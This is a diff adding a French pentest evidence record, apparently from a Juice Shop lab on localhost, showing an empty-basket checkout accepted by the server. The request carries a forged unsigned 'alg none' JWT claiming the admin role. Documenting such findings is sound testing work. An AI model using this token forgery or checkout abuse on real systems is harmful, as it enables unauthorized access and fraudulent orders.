@@ -1,0 +1,35 @@
+=== PREUVE T12 — commande panier vide ===
+Date (UTC)   : 2026-12-02T18:43:56Z
+Cible        : http://127.0.0.1:3000
+Compte       : A
+Outil        : script Python (requests) — à rejouer dans Caido Replay / Burp Repeater
+Référentiel  : A06:2025 Insecure Design
+Observation  : une commande est-elle créée avec un panier vide ?
+Verdict      : VULNÉRABLE
+
+--- REQUÊTE ---
+POST http://127.0.0.1:3000/rest/basket/7/checkout HTTP/1.1
+User-Agent: python-requests/2.33.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGci…[TRONQUÉ]
+Cookie: token=eyJhbGciOiAibm9uZSIsICJ0eXAiOiAiSldUIn0.eyJkYXRhIjogeyJpZCI6IDEsICJlbWFpbCI6ICJhZG1pbkBqdWljZS1zaC5vcCIsICJyb2xlIjogImFkbWluIn0sICJpYXQiOiAxNzk2MjM3MDM0LCAiZXhwIjogMTc5NjI0MDYzNH0.
+Content-Length: 0
+
+--- RÉPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 45
+ETag: W/"2d-kl9mlofehVMWUNVk5WMOuo2t+7c"
+Vary: Accept-Encoding
+Date: Wed, 02 Dec 2026 18:43:56 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"orderConfirmation":"59e6-62737acd609b222f"}
